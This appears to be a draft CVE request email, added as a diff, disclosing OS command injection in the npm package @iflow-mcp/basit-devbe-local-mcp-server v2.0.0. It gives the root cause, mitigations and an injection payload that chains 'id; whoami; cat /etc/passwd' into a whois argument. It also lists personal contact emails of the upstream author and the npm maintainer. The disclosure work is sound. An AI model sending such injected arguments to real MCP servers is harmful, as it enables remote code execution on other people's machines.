@@ -1,0 +1,95 @@
+主题：[CVE Request] OS Command Injection in npm package @iflow-mcp/basit-devbe-local-mcp-server v2.0.0 (RCE)
+
+收件人：disclose@securin.io
+
+---
+
+Hello Securin CNA team,
+
+I would like to request a CVE ID for an OS command injection vulnerability I discovered in the npm package "@iflow-mcp/basit-devbe-local-mcp-server" (version 2.0.0). This is an original, previously-unreported vulnerability that I have fully reproduced locally.
+
+=== 1. SUMMARY ===
+
+Vulnerability type: CWE-78 - Improper Neutralization of Special Elements used in an OS Command ("OS Command Injection")
+
+Affected vendor: iflow-mcp (npm scope)
+Affected product: @iflow-mcp/basit-devbe-local-mcp-server
+Affected version: 2.0.0 (the only/latest published version)
+Ecosystem: npm (Node.js)
+
+Attack vector: Network (Streamable HTTP transport, POST /mcp)
+Attack complexity: Low
+Privileges required: None (default "development" mode has no authentication)
+User interaction: None (also triggerable via indirect prompt injection)
+Impact: High - Remote Code Execution (RCE) with server process privileges
+
+Suggested CVSS 3.1: 9.8 (AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)
+
+=== 2. ROOT CAUSE ===
+
+Multiple MCP tool handlers build shell command strings by directly concatenating attacker-controlled tool arguments, then execute them with child_process.exec(), which defaults to shell:true. No input validation, escaping, or allowlist is applied.
+
+Affected tools and their injected parameters:
+- whois        -> query
+- which        -> command
+- ping         -> host
+- traceroute   -> host
+- dns_lookup   -> host
+- port_scan    -> host
+- disk_usage   -> path (double-quoted, bypassable via a quote character)
+
+=== 3. PROOF OF CONCEPT (deterministic, reproduced) ===
+
+Vulnerable code path (dist/utils/shell.js):
+
+  import { exec } from "child_process";
+  import { promisify } from "util";
+  export const execAsync = promisify(exec); // exec => shell:true
+
+Vulnerable tool (dist/tools/network/whois.js):
+
+  const { stdout } = await execAsync(`whois ${query} 2>&1`, { timeout: 10000 });
+
+Exploit: submit a tools/call for "whois" with the argument:
+
+  {"query": "example.com; id; whoami; cat /etc/passwd"}
+
+The server then executes:
+
+  whois example.com; id; whoami; cat /etc/passwd 2>&1
+
+I reproduced this locally on macOS (Node 22). Injecting "echo VULN_CONFIRMED; id" produced:
+
+  VULN_CONFIRMED
+  uid=501(...) gid=20(...) ...
+
+confirming arbitrary command execution with the command output reflected back to the client.
+
+=== 4. MITIGATION / FIX ===
+
+1. Replace exec() with execFile()/spawn() using argument arrays and shell:false.
+2. Apply per-parameter allowlist validation:
+   - host        -> ^[A-Za-z0-9.\-:]{1,255}$
+   - port        -> integer range 1-65535
+   - query/command -> strict domain/IP allowlist, or avoid the shell entirely
+3. Enforce MCP_AUTH_TOKEN in all environments (currently only enforced when NODE_ENV=production).
+4. Run as non-root, container-isolated, with egress restrictions.
+
+=== 5. NOTE ON VENDOR / COORDINATION ===
+
+Upstream project: https://github.com/basit-devBE/Local-MCP
+Upstream author: Mohammed Basit Abdul (GitHub: basit-devBE)
+
+I identified the original author and contacted him directly at basitmohammed362@gmail.com on [date] (email obtained from his public commit history). I am awaiting his response.
+
+Important context for coordination: the npm package "@iflow-mcp/basit-devbe-local-mcp-server" is published under a bulk mirroring/redistribution account. The npm maintainer-of-record is "chatflowdev" (chatflowdev@gmail.com), who is NOT the original author — the "@iflow-mcp" scope mirrors thousands of third-party projects (the two maintainer accounts "chatflowdev" and "qystart" each publish over 5,000 packages). The package itself has no repository, no homepage, no license, and no bug-tracker fields on npm.
+
+Because the npm maintainer is a mirroring account rather than the original author, I would appreciate your assistance with vendor coordination as part of this CVE request. I am contacting the upstream author directly in parallel.
+
+=== 6. DISCOVERER / CREDIT ===
+
+Discovered by [your full name]. Discovery date: 2026-11-19.
+
+I confirm I have not publicly disclosed the details of this vulnerability prior to this submission.
+
+---
